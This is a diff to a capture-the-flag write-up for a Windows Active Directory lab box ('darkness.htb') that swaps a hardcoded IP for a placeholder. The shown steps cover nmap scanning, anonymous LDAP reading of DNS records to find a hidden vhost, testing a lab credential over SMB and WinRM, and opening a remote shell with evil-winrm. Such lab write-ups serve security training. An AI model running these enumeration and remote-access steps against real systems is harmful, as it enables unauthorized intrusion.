@@ -5,7 +5,7 @@
 Command:
 
 ```bash
-nmap -sC -sV 10.129.40.6 -oA nmap_output
+nmap -sC -sV <target_ip> -oA nmap_output
 ```
 
 The scan identifies the target as **Windows** and reveals a full Active Directory
@@ -38,7 +38,7 @@ Observations:
 Add the names to `/etc/hosts`:
 
 ```bash
-echo "10.129.40.6  darkness.htb DC01.darkness.htb DC01" | sudo tee -a /etc/hosts
+echo "<target_ip>  darkness.htb DC01.darkness.htb DC01" | sudo tee -a /etc/hosts
 ```
 
 ---
@@ -75,7 +75,7 @@ referrals), but the **AD-integrated DNS partition** (`DomainDnsZones`) allows an
 anonymous read of its `dnsNode` objects:
 
 ```bash
-ldapsearch -x -H ldap://10.129.40.6 -b "DC=DomainDnsZones,DC=darkness,DC=htb" "(objectClass=dnsNode)" dc name
+ldapsearch -x -H ldap://<target_ip> -b "DC=DomainDnsZones,DC=darkness,DC=htb" "(objectClass=dnsNode)" dc name
 ```
 
 Among the standard SRV / `_msdcs` records, a non-default host record appears:
@@ -88,7 +88,7 @@ dc: devops-portal
 **`devops-portal`** is the hidden vhost the decoy site was hiding. Add it and probe it:
 
 ```bash
-echo "10.129.40.6  devops-portal.darkness.htb" | sudo tee -a /etc/hosts
+echo "<target_ip>  devops-portal.darkness.htb" | sudo tee -a /etc/hosts
 whatweb http://devops-portal.darkness.htb/
 ```
 
@@ -178,8 +178,8 @@ and confirm the `f.lastname` naming scheme.
 Validate the credential and confirm WinRM access:
 
 ```bash
-nxc smb   10.129.40.6 -u l.dustiness -p 'k7m3np9qx2vw'
-nxc winrm 10.129.40.6 -u l.dustiness -p 'k7m3np9qx2vw'
+nxc smb   <target_ip> -u l.dustiness -p 'k7m3np9qx2vw'
+nxc winrm <target_ip> -u l.dustiness -p 'k7m3np9qx2vw'
 ```
 
 ```text
@@ -190,7 +190,7 @@ WINRM  ... [+] DARKNESS.HTB\l.dustiness:k7m3np9qx2vw (Pwn3d!)
 shell:
 
 ```bash
-evil-winrm -i 10.129.40.6 -u l.dustiness -p 'k7m3np9qx2vw'
+evil-winrm -i <target_ip> -u l.dustiness -p 'k7m3np9qx2vw'
 ```
 
 ---
